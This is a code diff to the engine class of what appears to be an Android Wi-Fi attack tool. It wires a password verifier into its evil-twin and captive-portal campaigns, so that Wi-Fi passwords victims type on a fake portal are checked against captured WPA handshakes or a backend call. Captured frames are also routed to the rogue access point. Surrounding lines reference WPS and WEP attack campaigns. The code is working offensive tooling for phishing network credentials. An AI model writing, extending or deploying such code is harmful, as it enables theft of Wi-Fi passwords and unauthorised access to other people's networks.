@@ -295,7 +295,7 @@ public final class NativeEngine {
                         // monitor mode or packet injection still runs the attack.
                         startRootSupplicantWps(command.optString("bssid"),
                                 command.optJSONObject("options"));
-                    } else if (wifi4Attached || "portal".equals(kind) || "eviltwin".equals(kind)
+                    } else if (wifi4Attached || "eviltwin".equals(kind)
                             || "saenguine".equals(kind)) {
                         wifi4AttackCommand(command);
                     } else {
@@ -451,6 +451,8 @@ public final class NativeEngine {
      * pair is written to the vault once and reported as {@code capture_saved}.
      */
     private void capture(byte[] mpdu) {
+        EvilTwin active = twin;
+        if (active != null) active.onFrame(mpdu);
         int fc0 = mpdu[0] & 0xFF;
         int type = (fc0 >> 2) & 0x03;
         if (type == 2 && (mpdu[1] & 0x40) != 0) wep.feed(mpdu);
@@ -747,6 +749,28 @@ public final class NativeEngine {
         emitQuietly(reply);
     }
 
+    /** The vault check a password typed on the portal is run against. */
+    private opx.wifi.engine.portal.UserspaceAp.Verifier portalVerifier(String bssid) {
+        return password -> {
+            if (wifi4Attached) {
+                try {
+                    wifi4Configure();
+                    JSONObject reply = new JSONObject(PythonChip.backendText("verify_psk", bssid, password));
+                    return reply.optBoolean("ok");
+                } catch (Throwable failed) {
+                    AppLog.error("OpxEngine", failed);
+                }
+            }
+            for (Handshake handshake : handshakes.list()) {
+                if (bssid != null && !bssid.isEmpty() && !bssid.equalsIgnoreCase(handshake.bssid)) {
+                    continue;
+                }
+                if (Verify.psk(handshake, password)) return true;
+            }
+            return false;
+        };
+    }
+
     /** Start one campaign against one BSSID on the open adapter. */
     private void attack(JSONObject command) throws Exception {
         if (campaign != null) {
@@ -783,12 +807,19 @@ public final class NativeEngine {
             case "wep":
                 starting = new WepCampaign(adapter, bssid, options, wep);
                 break;
-            case "eviltwin":
-                starting = new EvilTwin(adapter, bssid, options, scan, false);
+            case "eviltwin": {
+                EvilTwin eviltwin = new EvilTwin(adapter, bssid, options, scan, false);
+                eviltwin.setVerifier(portalVerifier(bssid));
+                starting = eviltwin;
                 break;
+            }
             case "captive":
-                starting = new EvilTwin(adapter, bssid, options, scan, true);
+            case "portal": {
+                EvilTwin captive = new EvilTwin(adapter, bssid, options, scan, true);
+                captive.setVerifier(portalVerifier(bssid));
+                starting = captive;
                 break;
+            }
             default:
                 error(kind + " is not available yet");
                 return;
